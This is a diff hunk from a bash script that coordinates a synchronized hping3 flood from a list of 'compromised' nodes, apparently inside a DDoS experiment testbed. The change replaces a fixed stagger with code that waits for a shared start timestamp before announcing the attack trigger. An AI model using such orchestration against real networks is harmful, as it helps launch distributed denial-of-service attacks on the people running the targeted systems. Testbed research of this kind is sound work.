@@ -115,9 +115,24 @@ EOF
   echo "[$(date +%T.%N)] [+] hping3_attack.sh launched on $target (SSH exit code: $RC)"
 done
 
-# Brief stagger to ensure background processes are ready on all nodes
-sleep 1
-echo "[$(date +%T.%N)] Stagger complete. Proceeding to trigger..."
+# 1. Read the start timestamp and strip any accidental whitespace/carriage returns
+START_TIME=$(tr -d '[:space:]' < /MENTORED_READY)
+ATTACK_START=${ATTACK_START:-10} # Defaults to 10 if not already set in environment
+
+# 2. Calculate target unix timestamp
+WAIT_FOR_TIME=$((START_TIME + ATTACK_START))
+
+echo "[$(date +%T.%N)] [+] Waiting until $WAIT_FOR_TIME to trigger attack"
+
+# 3. Calculate remaining seconds and sleep once if the target is still in the future
+NOW=$(date +%s)
+REMAINING=$((WAIT_FOR_TIME - NOW))
+
+if (( REMAINING > 0 )); then
+    sleep "$REMAINING"
+fi
+
+echo "[$(date +%T.%N)] [!] Triggering attack now!"
 
 # Phase 5: TRIGGER — synchronized start on ALL nodes at once
 echo "[$(date +%T.%N)] Phase 5: Triggering synchronized hping3 attack on ${#COMPROMISED_IPS[@]} nodes..."
